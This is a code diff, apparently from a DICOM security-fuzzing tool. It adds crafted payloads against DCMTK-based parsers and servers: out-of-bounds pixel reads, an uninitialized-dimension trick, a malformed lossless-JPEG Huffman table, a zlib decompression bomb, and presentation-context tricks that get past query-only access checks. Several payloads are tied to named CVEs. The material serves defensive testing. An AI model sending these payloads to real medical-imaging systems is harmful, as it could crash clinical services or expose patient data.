+        shared_item = struct.pack('<HHI', 0xFFFE, 0xE000, len(shared_body)) + shared_body
+        shared_sq = (struct.pack('<HH2sHI', 0x5200, 0x9229, b'SQ', 0, len(shared_item))
+                     + shared_item)
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'CT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'Path^NonLeaf').encode(),
+            Element(0x0010, 0x0020, 'LO', 'PATH001').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            shared_sq,
+        ])
+        return AttackResult(
+            name='functional_group_path_nonleaf_confusion',
+            category='parser',
+            payload=payload,
+            description='SharedFunctionalGroupsSequence (5200,9229) with '
+                        'non-leaf SQ at (0018,1120)/(0028,1050) and scalar LO '
+                        'at (0028,9110) PixelMeasuresSequence',
+            expected_behavior='DcmPathProcessor/DcmTreeNode must null-check '
+                              'and reject non-leaf or non-sequence path nodes',
+            metadata={
+                'target_field': '(5200,9229) SharedFunctionalGroupsSequence',
+                'bug_class': 'non-leaf-sequence-path',
+                'coverage_scope': 'dcmpathprocessor-functional-groups',
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @staticmethod
+    def missing_or_wrong_vr_image_dimensions() -> AttackResult:
+        """Image dataset where Rows/Columns/BitsAllocated use string VR LO.
+
+        In DICOM volume readers using DCMTK,
+        ``unsigned short rows, cols, samplesPerPixel, bitsAllocated;`` are
+        uninitialized stack variables populated via ``ds->findAndGetUint16(...)``
+        without checking the return ``OFCondition``. Encoding ``(0028,0010)`` and
+        ``(0028,0011)`` with VR ``LO`` makes ``findAndGetUint16`` fail while
+        ``tagExistsWithValue`` still returns ``OFTrue``.
+        """
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', CT_IMAGE_STORAGE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'CT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'Uninit^Dims').encode(),
+            Element(0x0010, 0x0020, 'LO', 'UNINIT01').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0028, 0x0002, 'US', 1).encode(),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2').encode(),
+            Element.raw(0x00280010, b'LO', b'512 ').encode(),
+            Element.raw(0x00280011, b'LO', b'512 ').encode(),
+            Element(0x0028, 0x0100, 'US', 16).encode(),
+            Element(0x0028, 0x0101, 'US', 16).encode(),
+            Element(0x0028, 0x0102, 'US', 15).encode(),
+            Element(0x0028, 0x0103, 'US', 0).encode(),
+            Element.raw(0x7FE00010, b'OW', b'\x00' * 32).encode(),
+        ])
+        return AttackResult(
+            name='missing_or_wrong_vr_image_dimensions',
+            category='parser',
+            payload=payload,
+            description='Image dataset with (0028,0010) Rows and (0028,0011) '
+                        'Columns encoded as VR LO so findAndGetUint16 leaves '
+                        'stack dimensions uninitialized',
+            expected_behavior='Volume builder must check findAndGetUint16 '
+                              'return status and initialize stack dimensions',
+            metadata={
+                'target_field': '(0028,0010)/(0028,0011) Rows/Columns',
+                'bug_class': 'uninitialized-stack-variable',
+                'coverage_scope': 'unchecked-findandgetuint16-dimensions',
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'sop_class_uid': CT_IMAGE_STORAGE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @staticmethod
+    def charset_iconv_fallback_and_escape_truncation() -> AttackResult:
+        """Multi-valued ISO-2022 SpecificCharacterSet with invalid byte sequences.
+
+        When ``dset->convertCharacterSet(charset, "ISO_IR 192", ...)`` fails in
+        a DICOM scanner or C-FIND handler, ignoring the error can pass raw
+        invalid byte sequences into UTF-8 conversion and database insertion.
+        """
+        bad_text = b'\x1b$B\xff\xfe\x80\xc0\xaf\x00Hidden^AfterNul'
+        payload = b''.join([
+            Element(0x0008, 0x0005, 'CS', 'ISO 2022 IR 13\\ISO 2022 IR 87').encode(),
+            Element(0x0008, 0x0016, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'OT').encode(),
+            Element.raw(0x00081030, b'LO', bad_text).encode(),
+            Element.raw(0x0008103E, b'LO', bad_text).encode(),
+            Element.raw(0x00100010, b'PN', bad_text).encode(),
+            Element(0x0010, 0x0020, 'LO', 'CHARSET01').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+        ])
+        return AttackResult(
+            name='charset_iconv_fallback_and_escape_truncation',
+            category='parser',
+            payload=payload,
+            description='ISO 2022 IR 13\\ISO 2022 IR 87 SpecificCharacterSet '
+                        'with ill-formed escape/UTF-8 bytes and embedded NUL',
+            expected_behavior='Scanner/SCP must handle failed character-set '
+                              'conversion without truncation or invalid UTF-8 DB writes',
+            metadata={
+                'target_field': '(0008,0005) SpecificCharacterSet',
+                'bug_class': 'charset-fallback-confusion',
+                'coverage_scope': 'iconv-to-boost-locale-fallback',
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
                 'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
                 'sop_instance_uid': '1.2.3.4.5',
             },
@@ -886,6 +1212,10 @@ class ParserAttacks:
         yield cls.odd_length_values()
         yield cls.sequence_delimiter_in_defined_length()
         yield cls.private_creator_block_collision()
+        yield cls.explicit_vr_dictionary_type_confusion()
+        yield cls.functional_group_path_nonleaf_confusion()
+        yield cls.missing_or_wrong_vr_image_dimensions()
+        yield cls.charset_iconv_fallback_and_escape_truncation()
 
 
 # =============================================================================
@@ -969,8 +1299,8 @@ class ProtocolAttacks:
     @staticmethod
     def truncated_association() -> AttackResult:
         """A-ASSOCIATE-RQ truncated mid-packet."""
-        pkt = DICOM() / A_ASSOCIATE_RQ()
-        full = raw(pkt)
+        full = raw_associate_rq(
+            'TARGET', 'ATTACKER', VERIFICATION_SOP_CLASS_UID)
         payload = full[:len(full) // 2]
         return AttackResult(
             name='truncated_association',
@@ -1009,12 +1339,15 @@ class ProtocolAttacks:
 
     @staticmethod
     def double_association() -> AttackResult:
-        """Two A-ASSOCIATE-RQ packets (second should fail)."""
-        pkt = DICOM() / A_ASSOCIATE_RQ(
-            called_ae_title='TARGET',
-            calling_ae_title='ATTACKER',
-        )
-        pdu1, pdu2 = raw(pkt), raw(pkt)
+        """Two A-ASSOCIATE-RQ packets (second should fail).
+
+        Uses a complete A-ASSOCIATE-RQ with Application Context, Presentation
+        Context, and User Information so the peer accepts the first PDU and
+        transitions to Sta6 before the second A-ASSOCIATE-RQ arrives.
+        """
+        pdu1 = raw_associate_rq(
+            'TARGET', 'ATTACKER', VERIFICATION_SOP_CLASS_UID)
+        pdu2 = pdu1
         return AttackResult(
             name='double_association',
             category='protocol',
@@ -1162,8 +1495,8 @@ class ProtocolAttacks:
     @staticmethod
     def pdu_length_mismatch(inflate_by: int = 10000) -> AttackResult:
         """A-ASSOCIATE-RQ with length field inflated."""
-        pkt = DICOM() / A_ASSOCIATE_RQ()
-        pdu = raw(pkt)
+        pdu = raw_associate_rq(
+            'TARGET', 'ATTACKER', VERIFICATION_SOP_CLASS_UID)
 
         actual_len = struct.unpack('!I', pdu[2:6])[0]
         payload = pdu[:2] + struct.pack('!I', actual_len + inflate_by) + pdu[6:]
@@ -1219,32 +1552,33 @@ class ProtocolAttacks:
         """DIMSE command with invalid command field (0xDEAD).
 
         Black-box analogue of the invalid-DIMSE-message segfault class:
-        CVE-2024-34509 (dcmdata command-set parsing). The dcmnet sibling
-        CVE-2024-34508 is covered by the AFLNet net campaign, which mutates
-        full DIMSE sessions on the network-receive path.
+        CVE-2024-34509 (dcmdata command-set parsing) and CVE-2024-34508
+        (dcmnet DIMSE_parseCmdObject). Framed inside an established
+        association sequence (A-ASSOCIATE-RQ -> P-DATA-TF -> A-RELEASE-RQ)
+        so the PDU passes DUL Sta6 and reaches DIMSE_receiveCommand.
         """
+        assoc = raw_associate_rq(
+            'TARGET', 'ATTACKER', CT_IMAGE_STORAGE_SOP_CLASS_UID)
         cmd = C_STORE_RQ(
             affected_sop_class_uid=CT_IMAGE_STORAGE_SOP_CLASS_UID,
             affected_sop_instance_uid='1.2.3.4.5',
             message_id=1,
         )
         cmd.command_field = 0xDEAD  # Invalid!
-        # A command set travels inside a P-DATA-TF PDV, the same as its
-        # sibling pdata_without_association. Sent bare, the first byte of tag
-        # (0000,0000) lands where the PDU type belongs, so the peer's DUL
-        # rejects an unrecognised PDU and the command-set parser this payload
-        # is aimed at never runs.
         pdv = PresentationDataValueItem(
             context_id=1, is_last=1, is_command=1, data=raw(cmd),
         )
-        payload = raw(DICOM() / P_DATA_TF(pdv_items=[pdv]))
+        pdata = raw(DICOM() / P_DATA_TF(pdv_items=[pdv]))
+        release = raw_release_rq()
+        steps = [assoc, pdata, release]
         return AttackResult(
             name='invalid_command_field',
             category='protocol',
-            payload=payload,
-            description='DIMSE command with invalid field 0xDEAD',
-            expected_behavior='Target should reject invalid command',
-            metadata={'cve': 'CVE-2024-34509'},
+            payload=b''.join(steps),
+            description='DIMSE command with invalid field 0xDEAD after association',
+            expected_behavior='Target should reject invalid command without crashing',
+            metadata={'cve': 'CVE-2024-34509', 'related_cve': 'CVE-2024-34508',
+                      'steps': steps},
         )
 
     @classmethod
@@ -1317,7 +1651,7 @@ class MemoryAttacks:
         return AttackResult(
             name='fragment_count_bomb',
             category='memory',
-            payload=pixel.encode_element(implicit_vr=True),
+            payload=pixel.encode_element(implicit_vr=False),
             description='10,000 pixel fragments',
             expected_behavior='May exhaust memory tracking fragments',
             metadata={
@@ -1335,63 +1669,85 @@ class MemoryAttacks:
         offset_table = struct.pack('<I', num_offsets * 4)
         for i in range(num_offsets):
             offset_table += struct.pack('<I', (i * 0x10000000) & 0xFFFFFFFF)
-        
+
         data = struct.pack('<HH', 0x7FE0, 0x0010)  # Pixel Data tag
-        data += b'OW'
+        data += b'OB'
         data += b'\x00\x00'
         data += struct.pack('<I', 0xFFFFFFFF)  # Undefined length
-        data += struct.pack('<HH', 0xFFFE, 0xE000)  # Item tag
+        data += struct.pack('<HH', 0xFFFE, 0xE000)  # Basic Offset Table Item
         data += offset_table
-        
+        data += struct.pack('<HHI', 0xFFFE, 0xE000, 4) + b'\xFF\xD8\xFF\xD9'
+        data += struct.pack('<HHI', 0xFFFE, 0xE0DD, 0)  # Sequence Delimiter
+
         return AttackResult(
             name='offset_table_bomb',
             category='memory',
             payload=data,
             description=f'{num_offsets} fragment offsets pointing to huge addresses',
             expected_behavior='Parser may allocate or seek to huge addresses',
-            metadata={'bug_class': 'oob-offset', 'cve_related': 'CVE-2024-25578'}
+            metadata={'bug_class': 'oob-offset', 'cve_related': 'CVE-2024-25578',
+                      'transfer_syntax': '1.2.840.10008.1.2.4.50'}
         )
-    
+
     @staticmethod
-    def value_multiplicity_bomb() -> AttackResult:
-        """Element with extreme value multiplicity."""
-        value = '\\'.join(['X'] * 100000)
+    def value_multiplicity_bomb(count: int = 32767) -> AttackResult:
+        """Element with extreme value multiplicity.
+
+        32,767 single-char components separated by backslashes occupy 65,533
+        bytes (padded to 65,534 = 0xFFFE), the maximum 16-bit Explicit VR UI
+        value length without wrapping the 2-byte length field.
+        """
+        value = '\\'.join(['1'] * count)
         ds = Dataset() / Element(0x0008, 0x0018, 'UI', value)
-        
+
         return AttackResult(
             name='value_multiplicity_bomb',
             category='memory',
             payload=ds.encode(),
-            description='SOP Instance UID with 100,000 values',
+            description=f'SOP Instance UID with {count} values',
             expected_behavior='Parser may allocate huge string array',
-            metadata={'bug_class': 'resource-exhaustion'}
+            metadata={'bug_class': 'resource-exhaustion', 'vm_count': count}
         )
-    
+
     @staticmethod
-    def oversized_string_vr(size: int = 0x10000) -> AttackResult:
-        """String VR exceeding normal limits."""
+    def oversized_string_vr(size: int = 0xFFFE) -> AttackResult:
+        """String VR exceeding normal limits.
+
+        Defaults to 0xFFFE (65,534 bytes, 1,024x the 64-char PN limit and the
+        maximum even 16-bit Explicit VR length). When ``size > 0xFFFF``, uses
+        32-bit string VR UT so the 4-byte length is emitted on the wire rather
+        than truncating mod 65536.
+        """
         ds = Dataset()
-        ds = ds / Element(0x0010, 0x0010, 'PN', 'A' * size)  # Patient Name
-        
+        if size > 0xFFFF:
+            ds = ds / Element(0x0010, 0x4000, 'UT', 'A' * size)  # Patient Comments
+        else:
+            ds = ds / Element(0x0010, 0x0010, 'PN', 'A' * size)  # Patient Name
+
         return AttackResult(
             name='oversized_string_vr',
             category='memory',
             payload=ds.encode(),
-            description=f'Patient Name with {size} bytes',
+            description=f'String VR with {size} bytes',
             expected_behavior='Parser should handle or reject gracefully',
             metadata={'bug_class': 'oversized-value', 'size': size}
         )
-    
+
     @staticmethod
     def maximum_length_field() -> AttackResult:
-        """Element with 0xFFFFFFFF length."""
+        """Element with 0xFFFFFFFF length.
+
+        Uses 32-bit string VR UT so Explicit VR parsers read the 4-byte
+        0xFFFFFFFF length rather than reading the 2 reserved bytes after a
+        16-bit VR (like PN) as length 0.
+        """
         ds = Dataset() / Element.raw(
-            tag=0x00100010,
-            vr='PN',
+            tag=0x00104000,
+            vr='UT',
             length=0xFFFFFFFF,
             value=b'Test'
         )
-        
+
         return AttackResult(
             name='maximum_length_field',
             category='memory',
@@ -1475,7 +1831,7 @@ class MemoryAttacks:
         return AttackResult(
             name='encapsulated_frame_overflow',
             category='memory',
-            payload=pixel.encode_element(implicit_vr=True),
+            payload=pixel.encode_element(implicit_vr=False),
             description='JPEG with oversized segment length',
             expected_behavior='JPEG decoder should handle gracefully',
             metadata={
@@ -1483,6 +1839,229 @@ class MemoryAttacks:
                 'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
                 'sop_instance_uid': '1.2.3.4.5',
                 'transfer_syntax': '1.2.840.10008.1.2.4.50',
+            },
+        )
+
+    @staticmethod
+    def compressed_codestream_smaller_than_dicom_dimensions() -> AttackResult:
+        """Valid tiny compressed frame inside a 512x512 DICOM header.
+
+        Inverse of CVE-2024-22373: in DCMTK-based image loaders, ``DicomImage``
+        sizes its decoded ``DiPixel`` buffer from the compressed stream's
+        dimensions while downstream slice buffers allocate ``rows * cols``
+        from the outer DICOM
+        ``(0028,0010) Rows`` / ``(0028,0011) Columns`` tags and executes
+        ``memcpy(mData.get(), data, 2 * mXSize * mYSize)`` without checking
+        ``pixelData->getCount()``.
+        """
+        # Minimal valid 2x2 8-bit grayscale baseline JPEG (SOF0 2x2) inside a
+        # DICOM dataset declaring Rows=512, Columns=512.
+        tiny_jpeg = bytes.fromhex(
+            'FFD8FFE000104A46494600010100000100010000'
+            'FFDB004300080606070605080707070909080A0C140D0C0B0B0C1912130F'
+            '141D1A1F1E1D1A1C1C20242E2720222C231C1C2837292C30313434341F27'
+            '393D38323C2E333432FFC0000B080002000201011100FFC4001F00000105'
+            '01010101010100000000000000000102030405060708090A0B'
+            'FFDA0008010100003F00FBF5FFD9'
+        )
+        epd = EncapsulatedPixelData(transfer_syntax='1.2.840.10008.1.2.4.50')
+        epd.clear_offset_table()
+        epd.add_fragment(tiny_jpeg)
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', CT_IMAGE_STORAGE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'CT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'Codestream^Smaller').encode(),
+            Element(0x0010, 0x0020, 'LO', 'CODESTREAM01').encode(),
+            Element(0x0018, 0x0050, 'DS', '1.0').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0020, 0x0032, 'DS', '0\\0\\0').encode(),
+            Element(0x0020, 0x0037, 'DS', '1\\0\\0\\0\\1\\0').encode(),
+            Element(0x0028, 0x0002, 'US', 1).encode(),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2').encode(),
+            Element(0x0028, 0x0010, 'US', 512).encode(),   # DICOM Rows = 512
+            Element(0x0028, 0x0011, 'US', 512).encode(),   # DICOM Cols = 512 (vs 2x2 JPEG!)
+            Element(0x0028, 0x0030, 'DS', '1.0\\1.0').encode(),
+            Element(0x0028, 0x0100, 'US', 8).encode(),
+            Element(0x0028, 0x0101, 'US', 8).encode(),
+            Element(0x0028, 0x0102, 'US', 7).encode(),
+            Element(0x0028, 0x0103, 'US', 0).encode(),
+            Element.raw(0x7FE00010, b'OB', epd.encode(), length=0xFFFFFFFF).encode(),
+        ])
+        return AttackResult(
+            name='compressed_codestream_smaller_than_dicom_dimensions',
+            category='memory',
+            payload=payload,
+            description='2x2 JPEG codestream inside a 512x512 DICOM header so '
+                        'an image loader reads 262,144 pixels from a '
+                        '4-pixel DiPixel heap buffer',
+            expected_behavior='Volume builder must verify pixelData->getCount() '
+                              '>= rows * cols before copying decoded pixels',
+            metadata={
+                'bug_class': 'oob-read',
+                'coverage_scope': 'codestream-smaller-than-dicom-rows-cols',
+                'sop_class_uid': CT_IMAGE_STORAGE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+                'transfer_syntax': '1.2.840.10008.1.2.4.50',
+            },
+        )
+
+    @staticmethod
+    def enhanced_multiframe_offset_past_pixel_data() -> AttackResult:
+        """Enhanced CT multiframe image where frame * cols * rows overruns DiPixel.
+
+        Targets enhanced multi-frame DICOM volume loaders,
+        which computes ``unsigned long frameOffset = frame * cols * rows;`` and
+        passes ``pixelData->getData() + frameOffset`` to ``loadMonochromeSlice``
+        without verifying that ``(frame + 1) * cols * rows <= pixelData->getCount()``.
+        """
+        ENH_CT_SOP = '1.2.840.10008.5.1.4.1.1.2.1'
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', ENH_CT_SOP).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'CT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'EnhFrame^Offset').encode(),
+            Element(0x0010, 0x0020, 'LO', 'ENH01').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0028, 0x0002, 'US', 1).encode(),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2').encode(),
+            Element(0x0028, 0x0008, 'IS', '16').encode(),   # 16 frames
+            Element(0x0028, 0x0010, 'US', 256).encode(),
+            Element(0x0028, 0x0011, 'US', 256).encode(),
+            Element(0x0028, 0x0100, 'US', 16).encode(),
+            Element(0x0028, 0x0101, 'US', 16).encode(),
+            Element(0x0028, 0x0102, 'US', 15).encode(),
+            Element(0x0028, 0x0103, 'US', 0).encode(),
+            Element.raw(0x7FE00010, b'OW', b'\x00' * 128).encode(),
+        ])
+        return AttackResult(
+            name='enhanced_multiframe_offset_past_pixel_data',
+            category='memory',
+            payload=payload,
+            description='Enhanced CT (1.2.840.10008.5.1.4.1.1.2.1) declaring '
+                        '16 frames of 256x256x16-bit with 128-byte PixelData '
+                        '(frameOffset = frame*cols*rows OOB read)',
+            expected_behavior='Enhanced multiframe reader must bound '
+                              'frameOffset + cols*rows by pixelData->getCount()',
+            metadata={
+                'bug_class': 'oob-read',
+                'coverage_scope': 'enhanced-multiframe-frameoffset-oob',
+                'sop_class_uid': ENH_CT_SOP,
+                'sop_instance_uid': '1.2.3.4.5',
+                'preserve_sop_class': True,
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+            },
+        )
+
+    @staticmethod
+    def jpeg_lossless_ijg16_sof3_huffman_oob() -> AttackResult:
+        """16-bit Lossless JPEG (1.2.840.10008.1.2.4.70) SOF3 + oversubscribed DHT.
+
+        Targets DCMTK 3.6.6's bundled 16-bit IJG fork (``ijg16`` / ``dcmjpeg``)
+        when decoding ``JPEGLossless:Non-hierarchical-1stOrderPrediction`` with
+        ``BitsAllocated=16``, an over-subscribed ``DHT`` (``0xFFC4``) table,
+        and ``SOF3`` (``0xFFC3``) / ``SOS`` (``0xFFDA``) predictor ``Ss=7``.
+        """
+        JPEG_LOSSLESS_SV1 = '1.2.840.10008.1.2.4.70'
+        # SOI + DHT (with 16 code-length counts all set to 0xFF) + SOF3 (16-bit
+        # precision, 64x64, 1 component) + SOS (Ss=7, Se=0, Ah/Al=0x0F) + data + EOI.
+        dht_body = bytes([0x00]) + (b'\xFF' * 16) + bytes(range(32))
+        dht = b'\xFF\xC4' + struct.pack('>H', len(dht_body) + 2) + dht_body
+        sof3_body = struct.pack('>BHHB', 16, 64, 64, 1) + bytes([1, 0x11, 0])
+        sof3 = b'\xFF\xC3' + struct.pack('>H', len(sof3_body) + 2) + sof3_body
+        sos_body = bytes([1, 1, 0x00, 7, 0, 0x0F])
+        sos = b'\xFF\xDA' + struct.pack('>H', len(sos_body) + 2) + sos_body
+        codestream = b'\xFF\xD8' + dht + sof3 + sos + (b'\xAA\x55' * 16) + b'\xFF\xD9'
+
+        epd = EncapsulatedPixelData(transfer_syntax=JPEG_LOSSLESS_SV1)
+        epd.clear_offset_table()
+        epd.add_fragment(codestream)
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', CT_IMAGE_STORAGE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'CT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'IJG16^Lossless').encode(),
+            Element(0x0010, 0x0020, 'LO', 'IJG16').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0028, 0x0002, 'US', 1).encode(),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2').encode(),
+            Element(0x0028, 0x0010, 'US', 64).encode(),
+            Element(0x0028, 0x0011, 'US', 64).encode(),
+            Element(0x0028, 0x0100, 'US', 16).encode(),
+            Element(0x0028, 0x0101, 'US', 16).encode(),
+            Element(0x0028, 0x0102, 'US', 15).encode(),
+            Element(0x0028, 0x0103, 'US', 0).encode(),
+            Element.raw(0x7FE00010, b'OB', epd.encode(), length=0xFFFFFFFF).encode(),
+        ])
+        return AttackResult(
+            name='jpeg_lossless_ijg16_sof3_huffman_oob',
+            category='memory',
+            payload=payload,
+            description='16-bit JPEG Lossless SV1 (1.2.840.10008.1.2.4.70) '
+                        'SOF3 codestream with oversubscribed DHT counts and '
+                        'predictor Ss=7 targeting DCMTK ijg16',
+            expected_behavior='dcmjpeg/ijg16 must reject oversubscribed DHT '
+                              'tables and invalid lossless predictor parameters',
+            metadata={
+                'bug_class': 'codec-huffman-oob',
+                'coverage_scope': 'dcmjpeg-ijg16-lossless-sof3-dht',
+                'sop_class_uid': CT_IMAGE_STORAGE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+                'transfer_syntax': JPEG_LOSSLESS_SV1,
+            },
+        )
+
+    @staticmethod
+    def deflated_transfer_syntax_zlib_bomb() -> AttackResult:
+        """Deflated Explicit VR Little Endian (1.2.840.10008.1.2.1.99) zlib bomb.
+
+        Targets DCMTK ``DcmZLibInputFilter`` (``dcistrmz.cc``) when
+        ``DeflatedExplicitVRLittleEndian`` is negotiated (enabled by default in
+        ``DicomServer.cpp:133``). A tiny raw-deflate (``wbits=-15``) stream on
+        the wire expands into a high-ratio dataset in memory.
+        """
+        DEFLATED_TS = '1.2.840.10008.1.2.1.99'
+        uncompressed = b''.join([
+            Element(0x0008, 0x0016, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'OT').encode(),
+            Element(0x0010, 0x0010, 'PN', 'Deflate^Bomb').encode(),
+            Element(0x0010, 0x0020, 'LO', 'ZLIB01').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0028, 0x0010, 'US', 512).encode(),
+            Element(0x0028, 0x0011, 'US', 512).encode(),
+            Element(0x0028, 0x0100, 'US', 16).encode(),
+            Element.raw(0x7FE00010, b'OW', b'\x00' * (512 * 1024)).encode(),
+        ])
+        compressor = zlib.compressobj(level=9, wbits=-15)
+        deflated = compressor.compress(uncompressed) + compressor.flush()
+        if len(deflated) % 2:
+            deflated += b'\x00'
+        meta = standard_file_meta(
+            sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_instance_uid='1.2.3.4.5',
+            transfer_syntax=DEFLATED_TS,
+        )
+        return AttackResult(
+            name='deflated_transfer_syntax_zlib_bomb',
+            category='memory',
+            payload=part10_file(meta, dataset=deflated),
+            description='Deflated Explicit VR LE (1.2.840.10008.1.2.1.99) '
+                        f'stream compressing {len(uncompressed)}B into '
+                        f'{len(deflated)}B on the wire',
+            expected_behavior='SCP must bound inflated dataset size under '
+                              'DeflatedExplicitVRLittleEndian',
+            metadata={
+                'bug_class': 'decompression-bomb',
+                'coverage_scope': 'deflated-explicit-vr-le-zlib-expansion',
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+                'transfer_syntax': DEFLATED_TS,
+                'encoded_transfer_syntax': DEFLATED_TS,
             },
         )
 
@@ -1499,6 +2078,10 @@ class MemoryAttacks:
         yield cls.ow_vr_overflow()
         yield cls.lut_overflow()
         yield cls.encapsulated_frame_overflow()
+        yield cls.compressed_codestream_smaller_than_dicom_dimensions()
+        yield cls.enhanced_multiframe_offset_past_pixel_data()
+        yield cls.jpeg_lossless_ijg16_sof3_huffman_oob()
+        yield cls.deflated_transfer_syntax_zlib_bomb()
 
 
 # =============================================================================
@@ -1700,6 +2283,178 @@ class LogicAttacks:
             metadata={'cve': 'CVE-2024-33606'}
         )
 
+    @staticmethod
+    def cross_service_cfind_on_storage_context() -> AttackResult:
+        """Send C-FIND-RQ over a Presentation Context negotiated for Storage.
+
+        Proposes only ``SecondaryCaptureImageStorage`` during A-ASSOCIATE-RQ
+        (bypassing query/retrieve-only AE Title enforcement) and then sends a
+        ``C-FIND-RQ`` on that storage presentation context to test whether the
+        SCP validates abstract syntax per DIMSE command.
+        """
+        STUDY_ROOT_FIND = '1.2.840.10008.5.1.4.1.2.2.1'
+        assoc = raw_associate_rq(
+            'TARGET_SCP', 'UNAUTH_SCU', SECONDARY_CAPTURE_SOP_CLASS_UID)
+        identifier = (
+            Dataset()
+            / Element(0x0008, 0x0052, 'CS', 'STUDY')
+            / Element(0x0010, 0x0010, 'PN', '*')
+            / Element(0x0010, 0x0020, 'LO', '')
+            / Element(0x0020, 0x000D, 'UI', '')
+        )
+        pdata = _cfind_pdata_bytes(identifier, sop_class_uid=STUDY_ROOT_FIND,
+                                   message_id=1, implicit_vr=True)
+        release = raw_release_rq()
+        steps = [assoc, pdata, release]
+        return AttackResult(
+            name='cross_service_cfind_on_storage_context',
+            category='logic',
+            payload=b''.join(steps),
+            description='Negotiate SecondaryCaptureImageStorage on context ID 1 '
+                        '(bypassing qronly AE checks) then send Study Root '
+                        'C-FIND-RQ on context ID 1',
+            expected_behavior='SCP must verify that the presentation context '
+                              'abstract syntax matches C-FIND before executing '
+                              'the query',
+            metadata={
+                'coverage_scope': 'cross-service-presentation-context-auth-bypass',
+                'bug_class': 'presentation-context-command-confusion',
+                'steps': steps,
+            },
+        )
+
+    @staticmethod
+    def cross_service_cmove_on_verification_context() -> AttackResult:
+        """Send C-MOVE-RQ over a Presentation Context negotiated for Verification.
+
+        Companion to ``cross_service_cfind_on_storage_context``: negotiates
+        ``VerificationSOPClass`` (``1.2.840.10008.1.1``) to bypass Q/R-only
+        AE checks, then sends ``C-MOVE-RQ`` on Context ID 1.
+        """
+        STUDY_ROOT_MOVE = '1.2.840.10008.5.1.4.1.2.2.2'
+        assoc = raw_associate_rq(
+            'TARGET_SCP', 'UNAUTH_SCU', VERIFICATION_SOP_CLASS_UID)
+        identifier = (
+            Dataset()
+            / Element(0x0008, 0x0052, 'CS', 'STUDY')
+            / Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1')
+        ).encode(implicit_vr=True)
+        cmd = CVEAttacks._c_move_rq_command(STUDY_ROOT_MOVE, 'MOVEDEST', 1)
+        pdata = CVEAttacks._pdata(1, cmd, identifier)
+        release = raw_release_rq()
+        steps = [assoc, pdata, release]
+        return AttackResult(
+            name='cross_service_cmove_on_verification_context',
+            category='logic',
+            payload=b''.join(steps),
